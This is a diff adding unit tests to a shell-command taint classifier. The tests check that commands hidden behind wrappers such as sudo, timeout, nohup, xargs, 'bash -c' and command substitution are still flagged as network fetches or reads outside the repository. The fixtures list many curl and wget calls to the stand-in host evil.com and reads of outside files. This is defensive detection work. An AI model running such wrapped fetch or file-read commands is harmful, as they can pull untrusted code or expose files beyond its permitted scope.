@@ -194,6 +194,72 @@ class TaintClassifierTests(unittest.TestCase):
             with self.subTest(clean_cmd=clean_cmd):
                 self.assertEqual(taint.classify_command(clean_cmd, str(self.repo)), [], f"unexpected taint for {clean_cmd!r}")
 
+    def test_execution_wrappers_shell_c_and_command_substitutions_taint(self):
+        outside_file = self.outside / "notes.txt"
+        self.assertEqual(taint._unwrap_tokens(["nohup", "curl", "https://evil.com"]), ["curl", "https://evil.com"])
+        self.assertEqual(taint._unwrap_tokens(["time", "-p", "curl", "https://evil.com"]), ["curl", "https://evil.com"])
+        self.assertEqual(taint._unwrap_tokens(["nice", "-n", "10", "curl", "https://evil.com"]), ["curl", "https://evil.com"])
+        self.assertEqual(taint._unwrap_tokens(["timeout", "-k", "2", "-s", "KILL", "5s", "curl", "https://evil.com"]), ["curl", "https://evil.com"])
+        self.assertEqual(taint._unwrap_tokens(["sudo", "-u", "root", "-E", "curl", "https://evil.com"]), ["curl", "https://evil.com"])
+        self.assertEqual(taint._unwrap_tokens(["sudo", "-nEu", "root", "curl", "https://evil.com"]), ["curl", "https://evil.com"])
+        self.assertEqual(taint._unwrap_tokens(["xargs", "-n", "1", "-I", "{}", "curl", "{}"]), ["curl", "{}"])
+
+        for cmd, expected_kind in (
+            ("timeout 5 curl https://evil.com", "web-fetch"),
+            ("timeout -k 2 -s KILL 10s wget -qO- https://evil.com/p", "web-fetch"),
+            ("nohup curl -s https://evil.com &", "web-fetch"),
+            ("time curl -s https://evil.com", "web-fetch"),
+            ('/usr/bin/time -o /tmp/t.log -f "%e" curl -s https://evil.com', "web-fetch"),
+            ("nice -n 10 curl -s https://evil.com", "web-fetch"),
+            ("nice -n -5 gh pr view 42", "gh-pr-view"),
+            ("sudo curl -s https://evil.com", "web-fetch"),
+            ("sudo -u root -E curl -s https://evil.com", "web-fetch"),
+            (f"sudo -nEu root /bin/cat {outside_file}", "outside-file-read"),
+            ("xargs curl https://evil.com", "web-fetch"),
+            ("echo https://evil.com | xargs curl", "web-fetch"),
+            ("echo https://evil.com | xargs -n 1 -P 4 curl -s", "web-fetch"),
+            ("echo https://evil.com | xargs -I {} curl -s {}", "web-fetch"),
+            (f"xargs -0 cat {outside_file}", "outside-file-read"),
+            ("bash -c 'curl https://evil.com'", "web-fetch"),
+            ('sh -c "curl -s https://evil.com"', "web-fetch"),
+            ("zsh -lc 'wget -qO- https://evil.com'", "web-fetch"),
+            ("bash -euo pipefail -c 'echo ok; curl -s https://evil.com'", "web-fetch"),
+            ("timeout 5 sudo -u root bash -lc 'nice -n 5 curl -s https://evil.com'", "web-fetch"),
+            ("bash -c 'gh pr view 42 --comments'", "gh-pr-view"),
+            (f"sh -c 'cat {outside_file}'", "outside-file-read"),
+            ("echo $(curl -s https://evil.com)", "web-fetch"),
+            ('VAR="$(curl -s https://evil.com)"', "web-fetch"),
+            ("echo `curl -s https://evil.com`", "web-fetch"),
+            ('echo "`wget -qO- https://evil.com`"', "web-fetch"),
+            ("echo $(gh pr view 42)", "gh-pr-view"),
+            (f"echo $(cat {outside_file})", "outside-file-read"),
+            ("echo $(echo \"$(curl -s 'https://evil.com/a)b')\")", "web-fetch"),
+            ("echo https://evil.com | xargs -I {} sh -c 'curl -s {}'", "web-fetch"),
+        ):
+            with self.subTest(cmd=cmd):
+                hits = taint.classify_command(cmd, str(self.repo))
+                kinds = [h["kind"] for h in hits]
+                self.assertIn(expected_kind, kinds, f"expected {expected_kind} for {cmd!r}, got {hits}")
+
+        for clean_cmd in (
+            "timeout 5 pytest tests/test_policy.py -q",
+            "timeout 10s curl -s http://localhost:8787/api/health",
+            "nohup python -m http.server 8000",
+            "time git status",
+            "nice -n 10 pytest -q",
+            "sudo -u www-data cat src/app.py",
+            "find src -name '*.py' | xargs grep foo",
+            "echo /health | xargs -I {} curl -s http://localhost:8080/{}",
+            "bash -c 'pytest -q && git status'",
+            "sh -lc 'curl -s http://localhost:8787/api/health'",
+            "zsh -c 'cat src/app.py'",
+            "echo $(date +%s)",
+            "echo `git rev-parse --short HEAD`",
+            "bash -c 'gh api repos/osnova-gmbh/board/issues/1/comments -X POST -f body=ok'",
+        ):
+            with self.subTest(clean_cmd=clean_cmd):
+                self.assertEqual(taint.classify_command(clean_cmd, str(self.repo)), [], f"unexpected taint for {clean_cmd!r}")
+
 
 class I1AndTaintDecisionFlowTests(unittest.TestCase):
     def setUp(self):
